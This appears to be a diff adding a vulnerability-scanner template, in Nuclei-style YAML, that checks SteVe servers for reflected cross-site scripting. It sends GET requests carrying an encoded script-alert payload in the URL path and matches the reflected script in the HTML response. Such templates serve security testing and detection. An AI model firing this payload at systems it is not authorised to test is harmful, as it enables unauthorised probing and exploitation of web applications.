@@ -1,0 +1,29 @@
+id: steve-xss
+info:
+  name: SteVe - Cross-Site Scripting
+  severity: medium
+  tags:
+  - steve
+  - xss
+  - oss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/steve/services/"%3E%3Cscript%3Ealert(document.domain)%3C/script%3E/services/'
+  - '{{BaseURL}}/services/"%3E%3Cscript%3Ealert(document.domain)%3C/script%3E/services/'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <script>alert(document.domain)</script>/services/?stylesheet=1">
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
